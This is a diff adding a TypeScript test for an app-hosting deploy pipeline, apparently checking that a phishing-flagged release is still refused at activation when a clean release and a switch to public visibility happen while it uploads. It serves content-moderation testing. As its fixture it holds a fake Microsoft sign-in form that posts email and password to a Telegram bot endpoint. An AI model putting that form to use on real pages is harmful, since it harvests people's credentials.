@@ -314,3 +314,34 @@ describe("an upload that doesn't finish", () => {
     expect(bucket.objects.size).toBe(0);
   });
 });
+
+describe("a flagged release whose app is widened while it uploads (Council round 3)", () => {
+  test("is refused at activation once a clean release lifted the flag and the app went public meanwhile", async () => {
+    const owner = await store.users.upsert("flag-race@acme.com");
+    await store.abuse.approvePublicSharing(owner.id, "ops@easier.test", "test");
+    const { app } = await store.apps.createOrGet(owner, "flag-race");
+    const bucket = pausingBucket();
+    const pipeline = createDeployPipeline(store, new IapSseHub(store.db), undefined, undefined, {
+      client: bucket.client,
+      name: "test-bucket",
+    });
+    const kit = `<title>Sign in to your Microsoft account</title>
+      <form action="https://api.telegram.org/bot1:x/sendMessage"><input type="email"><input type="password"></form>`;
+    // The flagged release is checked (the app is private: it may go on, flagged) and its upload is in flight.
+    const flagged = pipeline.publish(app, owner, "human", { "index.html": text(kit) });
+    expect(await within(bucket.uploading, 2_000)).toBe("done");
+    expect((await store.apps.getById(app.id))?.content_flagged_at).toBeGreaterThan(0);
+
+    // A clean release goes live meanwhile (lifting the flag), and the owner makes the app public.
+    await pipeline.publish((await store.apps.getById(app.id))!, owner, "human", { "index.html": text("<h1>clean</h1>") });
+    expect((await store.apps.getById(app.id))?.content_flagged_at).toBe(0);
+    await store.apps.updateSharing(app.id, owner, { visibility: "public" });
+
+    bucket.release();
+    expect(await flagged.then(() => null, (e: { code?: string }) => e.code)).toBe("content_flagged");
+    const live = await store.apps.getById(app.id);
+    expect(live?.visibility).toBe("public");
+    expect(await store.db.get<{ n: number }>("SELECT COUNT(*) AS n FROM releases WHERE id = ? AND activated_at IS NOT NULL", live!.active_release_id)).toEqual({ n: 1 });
+    expect(await store.abuse.releaseFlag(live!.active_release_id)).toBeNull();
+  });
+});
